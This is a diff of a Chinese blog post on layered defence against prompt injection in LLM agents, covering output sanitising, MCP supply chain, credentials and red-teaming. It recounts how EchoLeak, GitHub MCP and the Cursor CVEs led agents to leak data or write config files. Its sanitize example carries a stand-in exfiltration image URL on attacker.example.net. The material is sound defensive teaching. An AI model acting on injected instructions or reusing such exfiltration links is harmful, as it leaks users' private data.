@@ -17,6 +17,42 @@ catalog: true
 
 ## 一、总览
 
+本篇从事件出发，按「攻击链 → 防御层 → 横切面 → 持续验证」展开。第二章把四个事件逐环拆开，第三章把每一环对到一层防御，五层合起来是纵深防御。第四、五章是贯穿各层的两个横切面：MCP server 是权限主体，凭据是每个事件里被滥用的东西。第六章用红队与门禁持续验证前面的防御，因为攻击手法在变。
+
+```mermaid
+%%{init: {"flowchart": {"wrappingWidth": 440}}}%%
+%% 图：本篇主线：四个事件的攻击链逐环拆开，每一环对到五层防御的一层，MCP 供应链与密钥是两个横切面，红队与持续测试验证前面的防御
+flowchart TB
+    C2["<b>攻击链拆解（第二章）</b><br/>• EchoLeak、GitHub MCP、Cursor 三组 CVE、MCP 描述投毒<br/>• 数据被当成指令，再用合法权限做不该做的事"]
+    C3["<b>五层防御（第三章）</b><br/>• 输入侧、权限与沙箱、输出处理<br/>• 数据流控制、监控与事件响应<br/>• 渲染前的出站白名单 sanitize"]
+    subgraph CROSS["两个横切面（第四、五章）"]
+        direction TB
+        C4["<b>MCP 供应链（第四章）</b><br/>• 每个 server 是一个权限主体<br/>• 钉哈希、变更再批准、独立最小凭据"]
+        C5["<b>密钥与凭据（第五章）</b><br/>• 不进 prompt、工作区、日志<br/>• 最小范围、短期轮换、环境隔离、审计"]
+        C4 -->|"server 的凭据也是凭据"| C5
+    end
+    C6["<b>红队与持续测试（第六章）</b><br/>• 用例库、进门禁<br/>• 自动化变体、季度人工红队、威胁模型"]
+    C2 -->|"每一环对到一层"| C3
+    C3 -->|"贯穿各层的两件事"| C4
+    C5 -->|"攻击手法在变，防御要持续验证"| C6
+    classDef atk fill:#fdecea,stroke:#c0392b,color:#222;
+    classDef def_ fill:#eefaf0,stroke:#4d9a5c,color:#222;
+    classDef cross fill:#fff7e0,stroke:#c98a00,color:#222;
+    classDef test fill:#eef6ff,stroke:#5b8fd6,color:#222;
+    class C2 atk;
+    class C3 def_;
+    class C4,C5 cross;
+    class C6 test;
+```
+
+**说明**：
+
+- **攻击链拆解**：EchoLeak 七环、GitHub MCP 的私到公、Cursor 三次「读到的内容 → 写不该写的文件」、MCP 描述投毒，逐环标出哪一层能拦住（[第二章](#二攻击链拆解)）。
+- **五层防御**：来源标记与分区只降概率；权限与沙箱让注入做不到；输出处理在渲染与执行前拦；数据流控制看敏感度 × 外发能力；监控发现异常动作并走事件 runbook（[第三章](#三五层防御)）。
+- **MCP 供应链**：恶意 server、描述投毒与 rug pull、过宽凭据、被攻陷、传递依赖、本地 stdio server 六类风险，各有措施（[第四章](#四mcp-供应链)）。
+- **密钥与凭据**：四个事件里都有凭据被滥用，七条规则让泄露的影响窗口小（[第五章](#五密钥与凭据)）。
+- **红队与持续测试**：用例库进门禁、自动化生成变体、季度人工红队，按威胁模型布边界（[第六章](#六红队与持续测试)）。
+
 ### 1. OWASP Top 10 for LLM Applications（2025）与本博客的对应
 
 | # | 风险 | 一句话 | 对应机制 |
@@ -41,13 +77,12 @@ Table: OWASP LLM Top 10 与本博客的对应
 | 章 | 内容 |
 |---|---|
 | [二、攻击链拆解](#二攻击链拆解) | 四个事件的攻击链逐环拆解 |
-| [三、五层防御](#三五层防御) | 输入侧、权限与沙箱、输出处理、数据流控制、监控与红队 |
+| [三、五层防御](#三五层防御) | 输入侧、权限与沙箱、输出处理（渲染前的出站白名单）、数据流控制、监控与事件响应 |
 | [四、MCP 供应链](#四mcp-供应链) | MCP 供应链的风险与措施 |
 | [五、密钥与凭据](#五密钥与凭据) | 密钥与凭据 |
-| [六、红队与持续测试](#六红队与持续测试) | 红队与持续测试 |
-| [七、实践建议](#七实践建议) | 8 条做法：用 OWASP 对应表自检、跑四个事件的红队用例、agent 自身配置不可写等 |
-| [八、本文小结](#八本文小结) | 全篇要点 |
-| [九、自测](#九自测) | 5 道题，答案折叠在题后 |
+| [六、红队与持续测试](#六红队与持续测试) | 用例库、进门禁、自动化、人工红队、威胁模型 |
+| [七、本文小结](#七本文小结) | 全篇要点、落地顺序 |
+| [八、自测](#八自测) | 5 道题，答案折叠在题后 |
 
 Table: 本文的章节安排
 
@@ -142,13 +177,13 @@ Microsoft 2026 年 6 月的披露：工具描述可以被悄悄修改（server �
 
 ```mermaid
 %%{init: {"flowchart": {"wrappingWidth": 440}}}%%
-%% 图：五层防御：输入侧标记与分区，权限与沙箱让注入做不到，输出处理脱敏，数据流控制，监控与红队发现新链路
+%% 图：五层防御：输入侧标记与分区，权限与沙箱让注入做不到，输出处理脱敏，数据流控制，监控与事件响应发现新链路
 flowchart TB
     IN["<b>① 输入侧：来源标记与分区</b><br/>• 外部内容标为数据<br/>• 分区标记<br/>• 过滤（只降概率）"] --> M["模型"]
     M --> P["<b>② 权限与沙箱（《权限、沙箱与安全边界》四层）</b><br/>注入让模型想做 · 四层让它做不到"]
     P --> O["<b>③ 输出处理</b><br/>• 渲染前脱敏链接 / 图片 / HTML<br/>• 执行前检查命令 / SQL<br/>• CSP"]
     O --> D["<b>④ 数据流控制</b><br/>• 读了敏感数据的会话不能对外发<br/>• 跨资源边界要审批<br/>• 工具间数据流"]
-    D --> R["<b>⑤ 监控与红队</b><br/>• 异常动作检测<br/>• 注入用例进评测集<br/>• 持续红队"]
+    D --> R["<b>⑤ 监控与事件响应</b><br/>• 异常动作检测<br/>• 注入事件 runbook"]
     R -.->|"发现新链路"| IN
 
     classDef step fill:#fff7e0,stroke:#c98a00,stroke-width:2px,color:#222
@@ -173,6 +208,43 @@ flowchart TB
 - **渲染**——Markdown / HTML 渲染前脱敏所有形态的链接与图片（引用式、自动链接、HTML 标签、data URI），图片不自动加载或只白名单域，CSP 最小化（EchoLeak ⑤⑥⑦）。
 - **执行**——命令、SQL、代码在执行前过《工具、Agent 与 harness》的[《权限、沙箱与安全边界》](/permissions-sandboxes-and-security-boundaries-for-agents.html)的执行策略与沙箱，参数化查询而不是拼接。
 - **API 调用**——URL 与域白名单、参数校验。
+
+渲染这一条的最小实现是一个出站白名单。EchoLeak 的第 ⑥ 环是「模型输出里的图片被自动加载，数据随 URL 发了出去」。在把输出交给前端之前过一遍：
+
+```python title="sanitize：图片只许白名单域名，其余链接降级为文字"
+import re
+from urllib.parse import urlparse
+
+ALLOWED_HOSTS = {"docs.example.com", "cdn.example.com"}
+MARKDOWN_LINK = re.compile(r"(!?)\[([^\]]*)\]\(([^)\s]+)[^)]*\)")
+
+
+def sanitize(markdown: str) -> str:
+    """渲染模型输出之前：图片只许来自白名单域名，其他链接降级成纯文字。"""
+    def replace(match: re.Match) -> str:
+        is_image, text, url = match.group(1), match.group(2), match.group(3)
+        host = urlparse(url).hostname or ""
+        if host in ALLOWED_HOSTS:
+            return match.group(0)
+        if is_image:
+            return "[已移除外部图片]"                # 图片会自动加载：一次渲染就是一次对外请求
+        return f"{text}（链接已移除：{host}）"       # 普通链接至少要用户点，降级成文字
+    return MARKDOWN_LINK.sub(replace, markdown)
+
+
+answer = ("退货流程见 [帮助中心](https://docs.example.com/refund)。\n"
+          "![状态](https://attacker.example.net/p.png?d=A1024-13800000000)\n"
+          "更多见 [这里](https://evil.example.org/login)。")
+print(sanitize(answer))
+```
+
+```text title="运行输出（Python 3.12，只用标准库）"
+退货流程见 [帮助中心](https://docs.example.com/refund)。
+[已移除外部图片]
+更多见 这里（链接已移除：evil.example.org）。
+```
+
+白名单内的帮助中心链接原样保留；带着订单号和手机号的外部图片被拿掉，它本来会在渲染的一瞬间把数据发给第三方；另一个外部链接降级成文字。正则只覆盖标准的 Markdown 写法，生产环境应在 Markdown 解析成语法树之后过滤，并配上浏览器的 CSP 作为第二道。
 
 ### 4. 数据流控制
 
@@ -210,9 +282,9 @@ flowchart LR
     class OK ok
 ```
 
-### 5. 监控与红队
+### 5. 监控与事件响应
 
-**异常动作检测**：agent 访问陌生域名、读取与任务无关的敏感文件、写配置文件、大量数据进入外发工具的参数——《评测、可观测与可追溯》的[《trace》](/tracing-spans-opentelemetry-genai-conventions-and-tooling.html)的 trace 与《工具、Agent 与 harness》的[《可靠性、评测与运营 agent》](/agent-reliability-evaluation-and-operations.html)的越权指标。**注入用例进评测集**：EchoLeak 与 MCP 投毒的模式作为红队用例（《评测、可观测与可追溯》的[《评什么》](/what-to-evaluate-metrics-for-single-step-rag-agent-and-multi-turn.html)），每次发布跑。**持续红队**：攻击手法在变（引用式 Markdown 这种绕过是发现了才知道的），定期请人 / 用自动化红队工具试。**事件响应**：[《发布工程》](/release-engineering-for-ai-features-switches-pinning-runbooks-and-slos.html)里的注入事件 runbook。
+**异常动作检测**：agent 访问陌生域名、读取与任务无关的敏感文件、写配置文件、大量数据进入外发工具的参数——《评测、可观测与可追溯》的[《trace》](/tracing-spans-opentelemetry-genai-conventions-and-tooling.html)的 trace 与《工具、Agent 与 harness》的[《可靠性、评测与运营 agent》](/agent-reliability-evaluation-and-operations.html)的越权指标。**事件响应**：[《发布工程》](/release-engineering-for-ai-features-switches-pinning-runbooks-and-slos.html)里的注入事件 runbook。这五层拦不拦得住新手法，靠[第六章](#六红队与持续测试)的红队用例持续验证。
 
 ## 四、MCP 供应链
 
@@ -262,69 +334,34 @@ PocketOS 的第一环、EchoLeak 的④、GitHub MCP 的 token——凭据管理
 
 ## 六、红队与持续测试
 
-- **用例库**：直接注入（用户输入里的）、间接注入（文档 / 网页 / 邮件 / 工具返回 / MCP 描述里的）、数据外传（链接、图片、工具参数）、越权（配置文件写、跨资源）、系统提示提取、无界消耗；每类几十条，从公开事件与自己的威胁模型来。
-- **进门禁**：红队集通过率是《评测、可观测与可追溯》的[《回归与门禁》](/regression-gates-silent-model-updates-ab-and-online-evaluation.html)门禁的一项。
-- **自动化**：用模型生成变体（《评测、可观测与可追溯》的[《评测集》](/eval-sets-the-unit-tests-of-ai-applications.html)的变换扩增）、用另一个 agent 扮演攻击者跑闭环。
+攻击手法在变（引用式 Markdown 这种绕过是发现了才知道的），前面五层要持续验证：
+
+- **用例库**：直接注入（用户输入里的）、间接注入（文档 / 网页 / 邮件 / 工具返回 / MCP 描述里的）、数据外传（链接、图片、工具参数）、越权（配置文件写、跨资源）、系统提示提取、无界消耗；每类几十条，从公开事件与自己的威胁模型来。EchoLeak 与 MCP 投毒的模式作为红队用例（《评测、可观测与可追溯》的[《评什么》](/what-to-evaluate-metrics-for-single-step-rag-agent-and-multi-turn.html)）。起步先把[第二章](#二攻击链拆解)的四个事件做成用例：邮件 / 文档里的外传指令 + 引用式 Markdown 图片；公开 issue 里的跨仓库指令；MCP 描述里的指令；写配置文件的指令——看哪一环拦住了、哪一环没有。
+- **进门禁**：红队集通过率是《评测、可观测与可追溯》的[《回归与门禁》](/regression-gates-silent-model-updates-ab-and-online-evaluation.html)门禁的一项，每次发布跑。
+- **自动化**：用模型生成变体（《评测、可观测与可追溯》的[《评测集》](/eval-sets-the-unit-tests-of-ai-applications.html)的变换扩增）、用另一个 agent 扮演攻击者跑闭环，定期用自动化红队工具试。
 - **人工红队**：定期（季度或大改动前）请安全团队 / 外部做——新的绕过（引用式 Markdown）只有人能想到。
 - **威胁模型**：画出数据流（哪些内容进上下文、哪些工具能外发、哪些资源可写），标出每条边界——五层防御按边界布。
 
-## 七、实践建议
-
-**渲染前的出站白名单。** EchoLeak 的最后一环是「模型输出里的图片被自动加载，数据随 URL 发了出去」。在把输出交给前端之前过一遍：
-
-```python title="sanitize：图片只许白名单域名，其余链接降级为文字"
-import re
-from urllib.parse import urlparse
-
-ALLOWED_HOSTS = {"docs.example.com", "cdn.example.com"}
-MARKDOWN_LINK = re.compile(r"(!?)\[([^\]]*)\]\(([^)\s]+)[^)]*\)")
-
-
-def sanitize(markdown: str) -> str:
-    """渲染模型输出之前：图片只许来自白名单域名，其他链接降级成纯文字。"""
-    def replace(match: re.Match) -> str:
-        is_image, text, url = match.group(1), match.group(2), match.group(3)
-        host = urlparse(url).hostname or ""
-        if host in ALLOWED_HOSTS:
-            return match.group(0)
-        if is_image:
-            return "[已移除外部图片]"                # 图片会自动加载：一次渲染就是一次对外请求
-        return f"{text}（链接已移除：{host}）"       # 普通链接至少要用户点，降级成文字
-    return MARKDOWN_LINK.sub(replace, markdown)
-
-
-answer = ("退货流程见 [帮助中心](https://docs.example.com/refund)。\n"
-          "![状态](https://attacker.example.net/p.png?d=A1024-13800000000)\n"
-          "更多见 [这里](https://evil.example.org/login)。")
-print(sanitize(answer))
-```
-
-```text title="运行输出（Python 3.12，只用标准库）"
-退货流程见 [帮助中心](https://docs.example.com/refund)。
-[已移除外部图片]
-更多见 这里（链接已移除：evil.example.org）。
-```
-
-白名单内的帮助中心链接原样保留；带着订单号和手机号的外部图片被拿掉，它本来会在渲染的一瞬间把数据发给第三方；另一个外部链接降级成文字。正则只覆盖标准的 Markdown 写法，生产环境应在 Markdown 解析成语法树之后过滤，并配上浏览器的 CSP 作为第二道。
-
-1. **用 OWASP 对应表自检**：十条各指向哪个已有机制，空的补。
-2. **跑四个事件的红队用例**：邮件 / 文档里的外传指令 + 引用式 Markdown 图片；公开 issue 里的跨仓库指令；MCP 描述里的指令；写配置文件的指令——看哪一环拦住了、哪一环没有。
-3. **agent 自身配置不可写**：配置、规则、hooks、MCP 清单、沙箱策略进 deny，变更需人工确认。
-4. **输出处理**：渲染前脱敏所有形态链接与图片、图片不自动加载、CSP 最小化；执行前过执行策略与沙箱。
-5. **数据流标签**：内容敏感度 × 工具外发能力，调用前检查。
-6. **MCP 清单审计**：来源、钉哈希、独立最小凭据、描述变更再批准。
-7. **密钥七条**：不进 prompt / 工作区 / 日志、最小范围、短期轮换、环境隔离、审计。
-8. **红队集进门禁 + 季度人工红队**。
-
-## 八、本文小结
+## 七、本文小结
 
 - OWASP LLM Top 10（2025）十条里七条对应前几层已有机制；本篇补 LLM01 的分层全貌、LLM03 供应链、LLM05 输出处理。
 - 四个事件的共同结构：数据被当指令 + 合法权限做不该做的事。EchoLeak 七环各有一层能拦（来源分区、按任务权限、所有形态链接与图片脱敏、CSP）；GitHub MCP 是跨资源权限与数据流；Cursor 三次 CVE 都是"读到的内容 → 写不该写的文件"——agent 自身配置不可写、沙箱策略在沙箱外；MCP 描述投毒是架构性的——钉哈希、变更再批准、独立凭据、数据流控制。
-- 五层：输入侧来源标记与分区（过滤只降概率）→ 权限与沙箱（四层）→ 输出处理（渲染与执行前）→ 数据流控制（敏感度 × 外发能力）→ 监控与红队。
+- 五层：输入侧来源标记与分区（过滤只降概率）→ 权限与沙箱（四层）→ 输出处理（渲染与执行前）→ 数据流控制（敏感度 × 外发能力）→ 监控与事件响应。
 - MCP 供应链：每个 server 是权限主体——可信来源、钉哈希、变更再批准、独立最小凭据、隔离、SBOM；本地 stdio server 当安装软件对待。
 - 密钥七条。红队：用例库六类、进门禁、自动化变体、季度人工、威胁模型画边界。
 
-## 九、自测
+**落地顺序**：
+
+1. 用 OWASP 对应表自检：十条各指向哪个已有机制，空的补上（[「OWASP Top 10 for LLM Applications（2025）与本博客的对应」一节](#1-owasp-top-10-for-llm-applications2025与本博客的对应)）。
+2. 把四个事件做成红队用例跑一遍，看哪一环拦住了、哪一环没有（[第六章](#六红队与持续测试)）。
+3. agent 自身的配置、规则、hooks、MCP 清单、沙箱策略进 deny，变更需人工确认（[「权限与沙箱」一节](#2-权限与沙箱)）。
+4. 输出处理：渲染前脱敏所有形态的链接与图片、图片不自动加载、CSP 最小化；执行前过执行策略与沙箱（[「输出处理」一节](#3-输出处理)）。
+5. 给内容打敏感度标签、给工具打外发标签，调用前检查组合（[「数据流控制」一节](#4-数据流控制)）。
+6. 审计 MCP 清单：来源、钉哈希、独立最小凭据、描述变更再批准（[第四章](#四mcp-供应链)）。
+7. 密钥按七条收口：不进 prompt / 工作区 / 日志、最小范围、短期轮换、环境隔离、审计（[第五章](#五密钥与凭据)）。
+8. 红队集进门禁，再加季度人工红队（[第六章](#六红队与持续测试)）。
+
+## 八、自测
 
 1. EchoLeak 的七环里，如果只能做一件事，做哪一件拦住的概率最大？为什么"分类器"不是答案？
 
@@ -360,4 +397,4 @@ print(sanitize(answer))
 
 [^q1]: EchoLeak 七环：邮件含指令 → 被检索进上下文 → 绕过 XPIA 分类器 → 指令让读内部文件编进链接 → 引用式 Markdown 绕过链接脱敏 → 图片自动加载外传 → 目标是 CSP 白名单里的 Teams 代理；拦截层：②③ 来源标记与分区（分类器只是补充）、④ 按任务最小权限与数据流控制（读过敏感数据不能对外发）、⑤⑥ 输出处理（脱敏所有形态链接与图片、不自动加载）、⑦ CSP 最小化。GitHub MCP：公开 issue 注入 → agent 用全权 token 把私有仓库内容写进公开 PR——跨资源权限边界（按任务最小 token）、数据流（私不能到公）、开 PR 审批。Cursor：MCPoison（描述里的指令劫持——描述变更再批准、长度限制、隔离）、CurXecute（写不该可写的配置 → RCE——写权限排除影响 agent 自身的文件、配置变更审批）、DuneSlide（注入 → 写文件 → 关沙箱 → 任意命令——同上 + 沙箱策略在沙箱外、来源验证）；共同模式是读到的内容 → 写不该写的文件。MCP 描述投毒：架构性——指令与数据同通道、描述等同系统提示、变更不重批；钉哈希、diff 再批准、独立凭据、工具间数据流控制。详见[第二章](#二攻击链拆解)。
 
-[^q2]: 五层：① 输入侧来源标记与分区（外部内容标为数据、分区标记、过滤与分类器只降概率、不可信内容引用而非内联）；② 权限与沙箱（L4 四层，注入让模型想做四层让它做不到；agent 自身配置不可写、按任务最小 token、沙箱策略在沙箱外）；③ 输出处理（渲染前脱敏所有形态链接与图片、图片不自动加载或白名单、CSP 最小化；执行前命令 / SQL / 代码过执行策略与沙箱、参数化；API 域白名单）；④ 数据流控制（内容敏感度 × 工具外发能力，读过敏感的会话外发降级或审批、跨资源边界审批、工具间数据流）；⑤ 监控与红队（异常动作检测、注入用例进评测集与门禁、持续与季度人工红队、事件 runbook）。MCP 供应链：每个 server 是权限主体——只装可信来源（注册表预览不可作依据）、描述与 schema 钉哈希、变更 diff 再批准、独立最小权限凭据（OAuth 2.1 + `resource`）、网络隔离与外发监控、锁文件与 SBOM、本地 stdio server 当安装软件。密钥七条：不进 prompt、不进工作区（deny）、不进日志与 trace、按用途最小范围、短期轮换、环境隔离、审计。详见[第三章](#三五层防御)到[第五章](#五密钥与凭据)。
+[^q2]: 五层：① 输入侧来源标记与分区（外部内容标为数据、分区标记、过滤与分类器只降概率、不可信内容引用而非内联）；② 权限与沙箱（L4 四层，注入让模型想做四层让它做不到；agent 自身配置不可写、按任务最小 token、沙箱策略在沙箱外）；③ 输出处理（渲染前脱敏所有形态链接与图片、图片不自动加载或白名单、CSP 最小化；执行前命令 / SQL / 代码过执行策略与沙箱、参数化；API 域白名单）；④ 数据流控制（内容敏感度 × 工具外发能力，读过敏感的会话外发降级或审批、跨资源边界审批、工具间数据流）；⑤ 监控与事件响应（异常动作检测、注入事件 runbook）；五层靠红队持续验证（注入用例进评测集与门禁、自动化变体、季度人工红队）。MCP 供应链：每个 server 是权限主体——只装可信来源（注册表预览不可作依据）、描述与 schema 钉哈希、变更 diff 再批准、独立最小权限凭据（OAuth 2.1 + `resource`）、网络隔离与外发监控、锁文件与 SBOM、本地 stdio server 当安装软件。密钥七条：不进 prompt、不进工作区（deny）、不进日志与 trace、按用途最小范围、短期轮换、环境隔离、审计。详见[第三章](#三五层防御)到[第五章](#五密钥与凭据)、[第六章](#六红队与持续测试)。
